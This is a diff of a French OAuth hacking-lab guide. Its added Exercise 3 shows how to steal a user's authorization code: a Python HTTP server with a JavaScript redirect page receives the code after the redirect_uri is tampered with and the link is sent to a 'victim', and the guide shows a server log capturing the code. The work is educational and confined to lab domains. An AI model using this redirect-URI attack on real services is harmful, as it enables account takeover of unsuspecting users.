@@ -48,6 +48,8 @@ Procédez par étape :
 - vérifiez si certains paramètres sont vulnérables.    
 
 
+***
+
 
 ### Exercice n°1    
 **Observez les requêtes et interceptez le code de l'utilisateur**    
@@ -60,6 +62,8 @@ exemple :
 ?code=iUjpsNEDN15rNDvrxB8tdl2uPi38if9aA2n4QeOhabw    
 ```   
 
+
+***
 
 
 ### Exercice n°2
@@ -92,21 +96,53 @@ En acceptant les prochaines requêtes, vous verrez que vous serez redirigé vers
 Imaginez maintenant que le site sur laquelle le client est redirigé est malveillant et affiche une page similaire au site légitime ...     
 
 
+
+***
+
+
 ### Exercice n°3    
 **Forcer la redirection de l'utilisateur vers un site maitrisé**     
 
 Nous allons utiliser un site web local pour récupérer le code sans utiliser Burp. Vous allez voir qu'un simple lien modifié suffit à contourner la demande de code.    
-
+Mais avant :    
 - Vous devez être déconnecté de votre compte utilisateur.    
 - Burp doit avoir le proxy en mode passif (nous ne l'utiliserons pas).    
 
 
-Ouvrez une fenêtre de terminal et lancez un serveur HTTP en Python :    
+Ouvrez une fenêtre de terminal et lancez un serveur HTTP en Python sur le port 8000 en ayant pris soin de l'exécuter à partir d'un dossier vide :    
 ```    
+mkdir srvhttp
+cd srvhttp
 python3 -m http.server 8000
 ```     
+Pour permettre une redirection transparente pour l'utilisateur, créez une page web nommée _index.html_ qui contiendra la ligne suivante :    
+```
+<script>location="https://client-02.oauth.labs/"</script>
+```
+
+Faîtes maintenant un test. Ouvrez Firefox et rendez-vous sur _http://127.0.0.1:8000/index.html_, vous devriez arriver immédiatement sur _https://client-02.oauth.labs/_      
+
+Si votre redirection fonctionne, continuez ...     
 
 Rendez-vous sur https://client-02.oauth.labs et copiez le lien du bouton **Login with OAuth**     
+Modifiez ce lien pour rediriger le client vers votre serveur maîtrisé.     
+
+Le lien d'origine est similaire à celui-ci :     
+```    
+https://server-02.oauth.labs/oauth/authorize?client_id=482fa690-6e9c-4891-b27f-3834dc3d17ed&redirect_uri=https%3A%2F%2Fclient-02.oauth.labs%2Fcallback&response_type=code&scope=read%3Aprofile
+```    
+Une fois modifié, imaginez que vous l'envoyez à votre victime (via un raccourcisseur d'URL par exemple)... Et cliquez dessus !    
+
+Au final, sur votre serveur Web Python, vous devriez obtenir ceci :    
+```
+root@mail:~/srvhttp# python3 -m http.server 8000
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+127.0.0.1 - - [27/Apr/2026 23:55:46] "GET /index.html?code=3iAPgXojVC[.....]08TXN-3S3Ynsqc3IPvgTs HTTP/1.1" 200 -
+127.0.0.1 - - [27/Apr/2026 23:57:16] "GET / HTTP/1.1" 200 -
+```      
+Et votre navigateur a affiché la page de login de client-02.oauth.labs. Vous n'avez rien remarqué de bizarre...      
+
+Vous venez de voler le code de votre victime via une [attaque MITM](https://fr.wikipedia.org/wiki/Attaque_de_l%27homme_du_milieu)    
 
 
 
@@ -122,6 +158,9 @@ Rendez-vous sur https://client-02.oauth.labs et copiez le lien du bouton **Login
 **- A quel moment le code est échangé entre le serveur et le client ?** _(première requête ? avant authentification ? après authentification ? ...)_     
 
 
+
+**EXERCICE 3**    
+**- Savez-vous combien de temps un code reste valide par défaut ? Attention, je ne parle pas d'un jeton, mais d'abord du code ...    
 
 ** 
 
@@ -171,7 +210,7 @@ Le dossier d'installation doit contenir :
 - dossier `burpbrowser/`      
 - dossier `jre/`    
 
-** Pour exécuter Burp Suite Community Edition : **      
+** Pour exécuter Burp Suite Community Edition :**      
 
 ```bash    
 /usr/local/BurpSuiteCommunity/BurpSuiteCommunity    
@@ -232,3 +271,9 @@ Placez-vous dans le dossier oauth-labs\ et exécutez la commande : `make lab02`
 
 
 
+
+***
+
+***
+
+***
